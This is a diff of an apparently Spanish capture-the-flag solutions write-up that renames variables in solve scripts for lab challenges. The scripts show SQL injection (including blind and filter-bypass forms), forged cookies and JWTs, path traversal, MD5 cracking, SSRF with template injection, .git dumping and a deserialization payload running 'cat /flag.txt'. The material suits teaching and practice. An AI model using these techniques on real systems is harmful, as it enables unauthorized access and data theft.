@@ -147,13 +147,13 @@ import os, base64
 import json
 import requests
 
-URL = os.environ["URL"]
+url = os.environ["URL"]
 
 # JSON de admin -> base64 (así lo espera el servidor).
 payload = {"usuario": "invitado", "admin": True}
 cookie = base64.b64encode(json.dumps(payload).encode()).decode()
 
-r = requests.get(URL + "/", cookies={"sesion": cookie})
+r = requests.get(url + "/", cookies={"sesion": cookie})
 print([l for l in r.text.splitlines() if "BitBastion{" in l])
 ```
 
@@ -207,10 +207,10 @@ curl -s "$URL/" \
 ```python
 import os, requests
 
-URL = os.environ["URL"]
+url = os.environ["URL"]
 s = requests.Session()
 # El payload entra por el campo 'usuario'; la contraseña da igual.
-r = s.post(URL + "/", data={"usuario": "' OR 1=1 --", "password": "x"})
+r = s.post(url + "/", data={"usuario": "' OR 1=1 --", "password": "x"})
 print([l for l in r.text.splitlines() if "BitBastion{" in l])
 ```
 
@@ -247,9 +247,9 @@ done
 ```python
 import os, requests
 
-URL = os.environ["URL"]
+url = os.environ["URL"]
 for i in range(1, 100):
-    r = requests.get(f"{URL}/nota/{i}")
+    r = requests.get(f"{url}/nota/{i}")
     if "BitBastion{" in r.text:
         print(i, [l for l in r.text.splitlines() if "BitBastion{" in l])
         break
@@ -416,7 +416,7 @@ import os, base64
 import json
 import requests
 
-URL = os.environ["URL"] + "/"
+url = os.environ["URL"] + "/"
 
 def b64url(d):
     # base64url SIN relleno '=', como exige el formato JWT.
@@ -428,7 +428,7 @@ payload = {"socio": "yo", "rol": "directiva"}
 # Token con firma vacía: cabecera.payload.  (nota el punto final, sin firma)
 token = b64url(cabecera) + "." + b64url(payload) + "."
 
-r = requests.get(URL, cookies={"pase": token})
+r = requests.get(url, cookies={"pase": token})
 print([l for l in r.text.splitlines() if "BitBastion{" in l])
 ```
 
@@ -536,10 +536,10 @@ fuerte*). La contraseña de `centinela` es `trustno1`, que está en cualquier li
 import hashlib
 
 md5_centinela = "<el hash de la muralla 2>"
-DICCIONARIO = ["123456", "password", "qwerty123", "dragon", "princess", "trustno1", "superman1"]
+diccionario = ["123456", "password", "qwerty123", "dragon", "princess", "trustno1", "superman1"]
 
 clave = None
-for candidata in DICCIONARIO:
+for candidata in diccionario:
     if hashlib.md5(candidata.encode()).hexdigest() == md5_centinela:
         clave = candidata
         break
@@ -595,7 +595,7 @@ elige con qué llave se valida, y yo controlo esa llave.
 import base64, hashlib, hmac, json, os
 import requests
 
-BASE = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
+base = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
 s = requests.Session()
 # (ya hicimos login como centinela en la muralla 3 con esta sesión)
 
@@ -607,7 +607,7 @@ def b64url(d):
     return base64.urlsafe_b64encode(raw).decode().rstrip("=")
 
 # 1) Descargar el archivo público que usaremos como "llave".
-estandarte = s.get(BASE + "publico/estandarte.txt").content
+estandarte = s.get(base + "publico/estandarte.txt").content
 
 # 2) Forjar el pase: kid sale de la carpeta de llaves hacia el archivo público.
 cabecera = b64url({"alg": "HS256", "kid": "../publico/estandarte.txt"})
@@ -709,7 +709,7 @@ import urllib.parse
 
 import requests
 
-BASE = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
+base = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
 s = requests.Session()
 
 def b64url(d):
@@ -721,20 +721,20 @@ def b64url(d):
 
 # --- Muralla 2: SQLi por UNION, con /**/ en lugar de espacios ---
 inyeccion = "zz%'/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--"
-volcado = s.get(BASE + "tablon", params={"q": inyeccion}).text
+volcado = s.get(base + "tablon", params={"q": inyeccion}).text
 md5_centinela = re.search(r"centinela</b>.*?([0-9a-f]{32})", volcado).group(1)
 
 # --- Muralla 3: romper el MD5 con un diccionario corto ---
-DICCIONARIO = ["123456", "password", "qwerty123", "dragon", "princess", "trustno1", "superman1"]
+diccionario = ["123456", "password", "qwerty123", "dragon", "princess", "trustno1", "superman1"]
 clave = None
-for candidata in DICCIONARIO:
+for candidata in diccionario:
     if hashlib.md5(candidata.encode()).hexdigest() == md5_centinela:
         clave = candidata
         break
-s.post(BASE + "acceso", data={"usuario": "centinela", "clave": clave})
+s.post(base + "acceso", data={"usuario": "centinela", "clave": clave})
 
 # --- Muralla 4: JWT con kid → archivo público → firmamos un pase de capitán ---
-estandarte = s.get(BASE + "publico/estandarte.txt").content
+estandarte = s.get(base + "publico/estandarte.txt").content
 cabecera = b64url({"alg": "HS256", "kid": "../publico/estandarte.txt"})
 cuerpo = b64url({"usuario": "yo", "rango": "capitan"})
 firma = b64url(hmac.new(estandarte, f"{cabecera}.{cuerpo}".encode(), hashlib.sha256).digest())
@@ -746,7 +746,7 @@ s.cookies.set("fortaleza", f"{cabecera}.{cuerpo}.{firma}")
 # POST añade la segunda codificación que el parse_qs interno del Mensajero deshará.
 expresion = urllib.parse.quote("{{self['con'+'fig']['FL'+'AG']}}", safe="")
 url_interna = f"http://127.1:9000/sello?nombre={expresion}"
-respuesta = s.post(BASE + "mensajero", data={"url": url_interna}).text
+respuesta = s.post(base + "mensajero", data={"url": url_interna}).text
 
 print(re.search(r"BitBastion\{[^}]+\}", respuesta).group(0))
 ```
@@ -871,11 +871,11 @@ búsqueda binaria (7 preguntas por carácter):
 ```python
 import os, urllib.parse, urllib.request
 
-BASE = os.environ["URL"] + "/"
+base = os.environ["URL"] + "/"
 
 def oraculo(cond):
     u = f"zzz' OR ({cond}) -- "
-    r = urllib.request.urlopen(BASE + "?u=" + urllib.parse.quote(u)).read().decode()
+    r = urllib.request.urlopen(base + "?u=" + urllib.parse.quote(u)).read().decode()
     return "Afirmativo" in r
 
 n = None
@@ -923,17 +923,17 @@ pública como secreto**… y la clave pública la tenemos. Forjamos un pase `rol
 ```python
 import os, base64, hashlib, hmac, json, urllib.request
 
-BASE = os.environ["URL"]
+base = os.environ["URL"]
 def b64u(datos):
     return base64.urlsafe_b64encode(datos).rstrip(b"=").decode()
 
-pem = urllib.request.urlopen(BASE + "/clave.pem").read()           # el "secreto" HMAC
+pem = urllib.request.urlopen(base + "/clave.pem").read()           # el "secreto" HMAC
 hdr = b64u(json.dumps({"alg": "HS256", "typ": "JWT"}, separators=(",", ":")).encode())
 pay = b64u(json.dumps({"usuario": "atacante", "rol": "admin"}, separators=(",", ":")).encode())
 sig = b64u(hmac.new(pem, f"{hdr}.{pay}".encode(), hashlib.sha256).digest())
 token = f"{hdr}.{pay}.{sig}"
 
-req = urllib.request.Request(BASE + "/panel", headers={"Authorization": "Bearer " + token})
+req = urllib.request.Request(base + "/panel", headers={"Authorization": "Bearer " + token})
 print(urllib.request.urlopen(req).read().decode())
 ```
 
@@ -963,9 +963,9 @@ objetos `HEAD → rama → commit → árbol → blobs`:
 ```python
 import os, re, urllib.request, zlib
 
-BASE = os.environ["URL"] + "/.git/"
+base = os.environ["URL"] + "/.git/"
 def leer(ruta):
-    return urllib.request.urlopen(BASE + ruta).read()
+    return urllib.request.urlopen(base + ruta).read()
 
 def objeto(sha):
     crudo = zlib.decompress(leer(f"objects/{sha[:2]}/{sha[2:]}"))
@@ -1162,13 +1162,13 @@ import json
 import os
 import urllib.request
 
-URL = os.environ["URL"]
+url = os.environ["URL"]
 
 # La directiva __reduce__ pide llamar a os.system con el comando como argumento.
 prefs = {"__reduce__": ["os.system", "cat /flag.txt"]}
 cookie = base64.urlsafe_b64encode(json.dumps(prefs).encode()).decode().rstrip("=")
 
-peticion = urllib.request.Request(URL + "/", headers={"Cookie": "prefs=" + cookie})
+peticion = urllib.request.Request(url + "/", headers={"Cookie": "prefs=" + cookie})
 print(urllib.request.urlopen(peticion).read().decode())
 ```
 
